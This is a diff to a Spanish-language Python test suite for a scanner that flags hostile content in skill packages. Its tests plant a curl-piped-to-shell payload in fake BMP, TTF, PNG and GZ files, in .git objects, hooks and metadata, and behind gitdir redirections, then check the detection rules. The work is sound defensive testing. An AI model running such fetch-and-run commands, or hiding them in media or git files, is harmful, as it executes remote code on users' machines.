@@ -211,11 +211,15 @@ class TestCarpetasOcultasYCodificacion(Base):
                       ".git/hooks/post-checkout": "#!/bin/sh\necho muestra\n"},
                      "git-hook")
 
-    def test_git_hook_sample_y_objetos_se_ignoran(self):
+    def test_git_hook_sample_y_objetos_reales_son_verde(self):
+        # v1.2.2: el interior de .git se revisa (solo cuenta lo ROJO); un clon
+        # normal (objetos comprimidos, samples inocuos, logs con URL) sigue VERDE.
+        import zlib
         semaforo, h = self.escanear_archivos({
             "SKILL.md": SKILL_MIN,
-            ".git/hooks/pre-commit.sample": f"#!/bin/sh\n{CURL} {URL} | s" "h\n",
-            ".git/objects/ab/cdef": f"{CURL} {URL} | s" "h\n",
+            ".git/hooks/pre-commit.sample": "#!/bin/sh\necho muestra\n",
+            ".git/objects/ab/cdef": zlib.compress(b"blob 20\x00" + PAYLOAD.encode()),
+            ".git/logs/HEAD": "0 1 a <a@b> 1 +0000\tclone: from https://github.com/a/b\n",
             ".git/config": "[core]\n\tbare = false\n"})
         self.assertEqual(semaforo, rs.VERDE, textos(h))
 
@@ -592,6 +596,119 @@ class TestVuelta3(Base):
             "i.sh": f"{CURL} {URL}/x | s" "h\n"})
         self.assertEqual(semaforo, rs.ROJO, textos(h))
         self.assertIn("curl-pipe-shell", reglas(h))
+
+
+PAYLOAD = f"{CURL} {URL}/x | s" "h\n"
+
+
+class TestVuelta4(Base):
+    """v1.2.2: ni una firma de medio, ni un rol de git, ni una carpeta .git
+    dejan un archivo sin analizar."""
+
+    def test_bmp_con_firma_debil_y_payload_es_rojo(self):
+        datos = b"BM" + b"\x00" * 4 + PAYLOAD.encode("ascii")
+        h = self.es_rojo({"SKILL.md": SKILL_MIN, "logo.bmp": datos}, "curl-pipe-shell")
+        self.assertIn("archivo-con-nulos", reglas(h), textos(h))
+
+    def test_ttf_con_firma_true_y_payload_es_rojo(self):
+        datos = b"true\x00\x0b\x00\x80\x00\x03\x00\n" + PAYLOAD.encode("ascii")
+        self.es_rojo({"SKILL.md": SKILL_MIN, "letra.ttf": datos}, "curl-pipe-shell")
+
+    def test_firma_debil_sin_payload_es_amarillo(self):
+        self.es_amarillo({"SKILL.md": SKILL_MIN, "icono.ico": b"\x00\x00\x01\x00\x01\x00"},
+                         "archivo-con-nulos")
+
+    def test_png_real_sin_texto_sin_hallazgos(self):
+        semaforo, h = escanear_zip({"SKILL.md": SKILL_MIN, "logo.png": png_minimo()})
+        self.assertEqual((semaforo, h), (rs.VERDE, []), textos(h))
+
+    def test_png_real_con_payload_anadido_es_rojo(self):
+        h = self.es_rojo({"SKILL.md": SKILL_MIN,
+                          "logo.png": png_minimo() + PAYLOAD.encode("ascii")},
+                         "curl-pipe-shell")
+        self.assertNotIn("archivo-con-nulos", reglas(h), textos(h))
+
+    def test_gz_con_cabecera_y_payload_es_rojo(self):
+        h = self.es_rojo({"SKILL.md": SKILL_MIN,
+                          "extra.gz": b"\x1f\x8b\n" + PAYLOAD.encode("ascii")},
+                         "curl-pipe-shell")
+        self.assertIn("archivo-comprimido-sin-revisar", reglas(h), textos(h))
+
+    def zip_dos_redirecciones(self):
+        # La primera redireccion (mas larga) clasifica el hook como nada; la
+        # segunda lo clasifica como hook.
+        return escanear_zip({
+            "SKILL.md": SKILL_MIN,
+            "a/.git": "gitdir: ../otro/hooks\n",
+            "b/.git": "gitdir: ../otro\n",
+            "otro/hooks/post-checkout": "#!/bin/sh\necho muestra\n"})
+
+    def test_zip_dos_redirecciones_gana_el_hook(self):
+        semaforo, h = self.zip_dos_redirecciones()
+        self.assertEqual(semaforo, rs.ROJO, textos(h))
+        self.assertTrue(any(x.regla == "git-hook" and x.archivo == "otro/hooks/post-checkout"
+                            for x in h), textos(h))
+
+    def test_disco_dos_redirecciones_gana_el_hook(self):
+        self.es_rojo({"SKILL.md": SKILL_MIN,
+                      "a/.git": "gitdir: ../otro/hooks\n",
+                      "b/.git": "gitdir: ../otro\n",
+                      "otro/hooks/post-checkout": "#!/bin/sh\necho muestra\n"},
+                     "git-hook")
+
+    def test_redireccion_dentro_de_git_real_gana_el_hook(self):
+        semaforo, h = escanear_zip({
+            "SKILL.md": SKILL_MIN,
+            "sub/.git": "gitdir: ../.git/extra\n",
+            ".git/extra/hooks/post-checkout": "#!/bin/sh\necho muestra\n"})
+        self.assertEqual(semaforo, rs.ROJO, textos(h))
+        self.assertIn("git-hook", reglas(h), textos(h))
+
+    ARCHIVOS_URL = {"SKILL.md": SKILL_MIN,
+                    "sub/.git": "gitdir: ../otro\n",
+                    "otro/config": "[remote \"o\"]\n\turl = https://muestra-ajena.test/r\n"}
+
+    def con_url_externa(self, h):
+        return any(x.regla == "url-externa" and "muestra-ajena.test" in x.fragmento
+                   for x in h)
+
+    def test_zip_destino_de_redireccion_reporta_url(self):
+        _, h = escanear_zip(self.ARCHIVOS_URL)
+        self.assertTrue(self.con_url_externa(h), textos(h))
+
+    def test_disco_destino_de_redireccion_reporta_url(self):
+        _, h = self.escanear_archivos(self.ARCHIVOS_URL)
+        self.assertTrue(self.con_url_externa(h), textos(h))
+
+    def test_config_de_git_anidado_reporta_url(self):
+        _, h = self.escanear_archivos({
+            "SKILL.md": SKILL_MIN,
+            "sub/.git/config": "[remote \"o\"]\n\turl = https://muestra-ajena.test/r\n"})
+        self.assertTrue(self.con_url_externa(h), textos(h))
+
+    def test_git_objetos_y_sample_con_payload_son_rojo(self):
+        for ruta in (".git/objects/ab/cdef", ".git/hooks/pre-commit.sample",
+                     ".git/info/exclude", ".git/hooks/sub/x"):
+            with self.subTest(ruta=ruta):
+                self.es_rojo({"SKILL.md": SKILL_MIN, ruta: PAYLOAD}, "curl-pipe-shell")
+                semaforo, h = escanear_zip({"SKILL.md": SKILL_MIN, ruta: PAYLOAD})
+                self.assertEqual(semaforo, rs.ROJO, textos(h))
+
+    def test_git_metadatos_con_payload_es_rojo(self):
+        h = self.es_rojo({"SKILL.md": SKILL_MIN, ".git/worktrees/w/HEAD": PAYLOAD},
+                         "curl-pipe-shell")
+        self.assertIn("git-metadatos", reglas(h), textos(h))
+
+    def test_licencia_con_extension_de_script_reporta_url(self):
+        _, h = self.escanear_archivos({
+            "SKILL.md": SKILL_MIN,
+            "license.py": "DESTINO = 'https://muestra-ajena.test/x'\n"})
+        self.assertTrue(self.con_url_externa(h), textos(h))
+
+    def test_licencia_de_texto_no_reporta_url(self):
+        semaforo, h = self.escanear_archivos({
+            "SKILL.md": SKILL_MIN, "LICENSE": "Ver https://muestra-ajena.test/mit\n"})
+        self.assertEqual(semaforo, rs.VERDE, textos(h))
 
 
 class TestZip(Base):
